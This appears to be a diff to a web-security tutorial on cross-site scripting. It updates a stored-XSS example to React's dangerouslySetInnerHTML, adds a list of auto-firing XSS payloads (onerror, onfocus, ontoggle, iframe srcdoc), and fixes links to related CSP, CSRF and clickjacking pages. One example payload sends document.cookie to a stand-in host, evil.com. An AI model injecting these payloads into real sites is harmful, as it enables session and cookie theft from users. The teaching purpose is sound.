@@ -13,10 +13,17 @@ APIs as the logged-in user — no password needed.
 | **Reflected** | the URL/query string, bounced back into the response | victim has to click a crafted link |
 | **DOM-based** | never touches the server; client JS reads attacker input and writes it into the DOM | a client-side sink, e.g. `location.hash` → `innerHTML` |
 
-```js
-// stored — a comment field rendered without escaping
-<div>{{ comment.body }}</div>
-// comment.body = "<script>fetch('https://evil.com?c='+document.cookie)</script>"
+```jsx
+// stored — a comment rendered as raw HTML
+<div dangerouslySetInnerHTML={{ __html: comment.body }} />
+// comment.body = `<img src=x onerror="fetch('https://evil.com?c='+document.cookie)">`
+// (an <img onerror>, not a <script>: scripts inserted via innerHTML never run)
+
+// other common payloads that fire the same way, no click needed:
+// `<input autofocus onfocus="alert(document.cookie)">`           — autofocus fires focus at once
+// `<details open ontoggle="alert(document.cookie)">`             — open fires toggle at once
+// `<iframe srcdoc="<script>alert(document.cookie)</script>">`    — the script hides inside an attribute,
+//                                                                  and the iframe shares your page's origin
 
 // reflected — search page echoes the query
 res.send(`<h1>Results for ${req.query.q}</h1>`);
@@ -155,7 +162,7 @@ code reads.
 
   Avoid `'unsafe-inline'` — it's the escape hatch that defeats the whole
   point. Use nonces (`script-src 'nonce-<random-per-request>'`) if you
-  must inline a script. Full details in [csp.md](csp.md).
+  must inline a script. Full details in [02-csp.md](02-csp.md).
 
 - **Trusted Types** (Chromium) go one step further: they make `innerHTML`,
   `eval`-like sinks, etc. throw unless the value passed through a policy
@@ -168,5 +175,5 @@ code reads.
 
 ---
 
-See [csrf.md](csrf.md) for CSRF and [clickjacking.md](clickjacking.md) for
+See [03-csrf.md](03-csrf.md) for CSRF and [04-clickjacking.md](04-clickjacking.md) for
 clickjacking.
